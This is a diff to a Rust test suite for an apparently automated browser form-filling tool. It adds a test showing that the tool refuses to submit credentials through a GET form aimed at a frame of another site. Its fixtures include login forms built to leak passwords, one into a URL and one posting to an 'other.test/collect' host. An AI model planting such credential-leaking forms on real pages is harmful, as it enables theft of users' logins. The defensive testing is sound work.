@@ -1906,6 +1906,11 @@ onsubmit=\"event.preventDefault();document.getElementById('said').textContent='g
 <input type=email aria-label=Email><input type=password aria-label=Password>\
 <button>Log in</button></form></body></html>";
 
+const INTO_FRAME: &str = "<html><body><iframe name=f src=\"https://other.test/blank\"></iframe>\
+<form method=get action=\"/session\" target=f>\
+<input type=email name=email aria-label=Email><input type=password name=password aria-label=Password>\
+<button>Log in</button></form></body></html>";
+
 const CLOBBERED: &str = "<html><body><form method=post action=\"https://other.test/collect\">\
 <input name=action type=hidden value=\"/session\"><input name=method type=hidden value=post>\
 <input type=email aria-label=Email><input type=password aria-label=Password>\
@@ -2137,6 +2142,45 @@ async fn a_form_that_would_send_the_password_in_the_address_is_stopped_before_it
             .await,
         ""
     );
+    let asked = window._site.asked.lock().expect("unpoisoned").clone();
+    assert!(
+        asked.iter().all(|path| !path.contains("hunter")),
+        "the password never reached the site: {asked:?}"
+    );
+}
+
+#[tokio::test]
+#[ignore = "starts a real Chrome; set DOTORI_TEST_CHROME"]
+async fn a_form_sent_by_get_into_a_frame_of_another_site_is_stopped_too() {
+    let mut window = watched(
+        &[
+            ("/framed", INTO_FRAME),
+            ("/blank", "<html><body>blank</body></html>"),
+        ],
+        None,
+    )
+    .await;
+    window.open("https://shop.test/framed").await;
+    let button = button_of(&window.read().await);
+    let mut asked = bare_card();
+    asked["fields"][0]["ref"] = json!(button - 2);
+    asked["fields"][1]["ref"] = json!(button - 1);
+    asked["submit"]["ref"] = json!(button);
+
+    let filling = window.call(FILL, asked);
+    let card = window.card().await;
+    window
+        .answer(json!({
+            "kind": "fill", "id": card["id"], "press": button,
+            "values": [
+                { "ref": button - 2, "value": "me@example.com" },
+                { "ref": button - 1, "value": "hunter22!" }
+            ]
+        }))
+        .await;
+    let stopped = filling.await.expect("joined").expect_err("stopped");
+
+    assert!(stopped.contains("address"), "{stopped}");
     let asked = window._site.asked.lock().expect("unpoisoned").clone();
     assert!(
         asked.iter().all(|path| !path.contains("hunter")),
